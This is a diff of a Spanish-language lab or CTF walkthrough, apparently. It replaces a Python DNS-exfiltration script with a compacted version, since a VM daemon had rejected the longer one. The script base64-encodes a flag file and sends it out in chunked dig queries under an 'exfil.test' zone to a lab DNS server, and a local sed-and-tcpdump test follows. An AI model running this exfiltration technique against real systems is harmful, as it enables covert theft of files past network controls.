@@ -277,53 +277,26 @@ echo
 
 ## 6. Chop Chop (igual, con más datos por query)
 
-📍 **Terminal única — crear `ex.sh`**:
+📍 **Terminal única — crear `ex.sh`**. El primer intento con nombres de variable largos y
+manejo de `sys.argv` dio `400 Script too large` (el daemon de la VM tiene un límite de tamaño) —
+esta versión es la misma lógica pero compacta, con IP/path hardcodeados (para la prueba local se
+genera una variante con `sed`, más abajo):
 
 ```bash
 cat > ex.sh << 'EOF'
 #!/usr/bin/env python3
-import base64
-import subprocess
-import sys
-import time
-
-FLAG = sys.argv[1] if len(sys.argv) > 1 else "/home/finn/finn_flag"
-DNS_SERVER = sys.argv[2] if len(sys.argv) > 2 else "10.168.192.2"
-
-ZONE = "exfil.test"
-CHUNK_SIZE = 220  # bytes de base64 por query (repartidos en varias etiquetas de 55)
-LABEL_SIZE = 55   # por debajo del limite de 63 de una etiqueta DNS
-
-with open(FLAG, "rb") as f:
-    data = f.read()
-
-encoded = base64.urlsafe_b64encode(data).decode().rstrip("=")
-chunks = [encoded[i:i + CHUNK_SIZE] for i in range(0, len(encoded), CHUNK_SIZE)]
-total = len(chunks)
-
-processes = []
-for index, chunk in enumerate(chunks, start=1):
-    seq = f"{index:06d}-{total:06d}"
-    labels = [chunk[i:i + LABEL_SIZE] for i in range(0, len(chunk), LABEL_SIZE)]
-    qname = ".".join([seq] + labels + [ZONE]) + "."
-    cmd = ["dig", f"@{DNS_SERVER}", qname, "A", "+time=1", "+tries=1", "+notcp", "+noedns", "+nosearch"]
-    processes.append(subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL))
-
-deadline = time.monotonic() + 3.0
-for p in processes:
-    remaining = deadline - time.monotonic()
-    if remaining <= 0:
-        break
-    try:
-        p.wait(timeout=remaining)
-    except subprocess.TimeoutExpired:
-        pass
-
-for p in processes:
-    if p.poll() is None:
-        p.kill()
-for p in processes:
-    p.wait()
+import base64,subprocess,time
+F="/home/finn/finn_flag"
+S="10.168.192.2"
+e=base64.urlsafe_b64encode(open(F,"rb").read()).decode().rstrip("=")
+c=[e[i:i+220] for i in range(0,len(e),220)]
+t=len(c)
+for i,x in enumerate(c,1):
+    s=f"{i:06d}-{t:06d}"
+    l=[x[j:j+55] for j in range(0,len(x),55)]
+    q=".".join([s]+l+["exfil.test"])+"."
+    subprocess.Popen(["dig",f"@{S}",q,"A","+time=1","+tries=1","+notcp","+noedns","+nosearch"],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)
+time.sleep(2)
 EOF
 chmod +x ex.sh
 ```
@@ -383,7 +356,9 @@ sudo tcpdump -ni lo -s0 -w /tmp/chop_test.pcap 'udp dst port 53'
 📍 **Terminal 2 — prueba local**:
 
 ```bash
-python3 ex.sh /tmp/test_flag 127.0.0.1
+sed -e 's#/home/finn/finn_flag#/tmp/test_flag#' -e 's/10\.168\.192\.2/127.0.0.1/' ex.sh > ex_local_test.py
+chmod +x ex_local_test.py
+./ex_local_test.py
 ```
 
 Cortá el `tcpdump` de la Terminal 1 (Ctrl+C) y decodificá:
